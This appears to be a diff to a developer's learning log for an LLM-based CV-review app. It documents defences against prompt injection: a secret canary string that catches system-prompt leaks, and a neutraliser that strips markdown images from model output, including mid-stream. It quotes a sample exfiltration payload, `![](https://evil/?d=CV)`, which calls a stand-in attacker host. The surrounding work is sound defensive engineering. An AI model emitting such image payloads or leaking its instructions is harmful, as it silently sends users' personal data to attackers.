@@ -71,14 +71,20 @@ whenever a new concept enters the app.
   *fail closed* stops the request and asks the user to retry; *fail open* lets it through
   unchecked. Security checks normally fail closed: an attacker should not win by making the check
   crash. The cost is that an outage of the cheap model also blocks legitimate users.
-- **Output checks & prompt canaries (Layer 3 — Slice 3.3a):** Deterministic code checks run on what
-  the model *returns* — free, instant, and no extra LLM call. A **prompt canary** is a secret random
-  string loaded from the environment (`PROMPT_CANARY`, never committed to a public repo) and hidden
-  in the system prompt. If an injection tricks the model into quoting its system instructions
-  verbatim, the canary appears in the reply; code withholds the reply (`"This reply was withheld."`)
-  and logs only the event kind (`canary_leak`, never the canary or CV PII). In production, that
-  warning feeds an alarm (Sentry/Datadog/Slack), captures the input in a separate access-controlled,
-  PII-redacted audit store for forensics, and triggers canary rotation.
+- **Output checks & prompt canaries (Layer 3 — Slices 3.3a & 3.3b):** Deterministic code checks run
+  on what the model *returns* — free, instant, and no extra LLM call:
+  - **Prompt canary (3.3a):** A secret random string loaded from the environment (`PROMPT_CANARY`,
+    never committed to a public repo) and hidden in the system prompt. If an injection tricks the
+    model into quoting its system instructions verbatim, code withholds the reply
+    (`"This reply was withheld."`) and logs only `canary_leak` (never the canary or CV PII). In
+    production, that warning feeds an alarm (Sentry/Datadog/Slack), captures forensics only in a
+    separate access-controlled PII-redacted store, and triggers canary rotation.
+  - **Markdown image exfiltration defence (3.3b):** A markdown image `![](https://evil/?d=CV)` causes
+    the browser to fetch the URL automatically on render — even mid-stream — silently leaking user
+    data. Neutralise `![alt](url)` to plain text `"(image removed)"` before rendering (leaving
+    ordinary `[text](url)` links alone), log only `urlsplit(...).hostname` (never the path or query
+    string), and for streamed replies buffer any trailing incomplete image prefix (`!`, `![alt`,
+    `![alt]`, `![alt](url`) across chunk boundaries in a generator before `st.write_stream` draws it.
 - **Server-side validation:** Browser limits (`max_chars`, disabled inputs) are UX hints only —
   re-validate length, enum values, and state server-side so forged requests can't bypass them.
 
@@ -336,3 +342,21 @@ One entry per slice, 3–5 lines: what I should now understand. Doubles as revie
   (immutable copy-with-update, like `{ ...obj, ... }`), `any(...)` (like `.some(...)`), and pytest's
   `caplog` fixture (like `vi.spyOn(logger, "warn")`). Not yet checked in a real run with a local
   `PROMPT_CANARY`.
+
+## 3.3b Output checks: markdown image neutraliser
+
+- `security/output.py`: `neutralise_images` replaces inline `![alt](url)` with plain text
+  `"(image removed)"` (no markdown link syntax) and logs only `markdown_image host=<hostname>` via
+  `urllib.parse.urlsplit` so exfiltrated CV data in the path or query string never lands in logs.
+  Ordinary `[text](url)` links stay intact. Wired into `check_output` (canary checked first) and
+  `check_scorecard` across `verdict`, `strengths`, and `improvements`.
+- Streaming (`neutralise_stream`): a generator (`Iterable[str] -> Iterator[str]`, like TS
+  `function*`) holds back any trailing incomplete image fragment (`!`, `![alt`, `![alt]`,
+  `![alt](url`) anchored to `$` across chunk boundaries, releasing safe text immediately and
+  flushing leftovers at stream end.
+- `app.py`: `ask_model` pipes `ReplyStream` through `neutralise_stream` before `st.write_stream` so
+  images never render mid-stream, and uses `replace(stream.reply, text=shown_text)` to keep token
+  metadata while reusing the already-cleaned text (avoiding duplicate image warnings).
+- 220 tests pass (`ruff`, `pyright`, `pytest`). Python seen here: raw strings (`r"..."`), named
+  capture groups (`(?P<target>...)`), `re.sub` with a callback, `yield` / `yield from` (`yield*`),
+  string slicing (`buffer[:i]`), and tuple unpacking (`safe, pending = ...`).
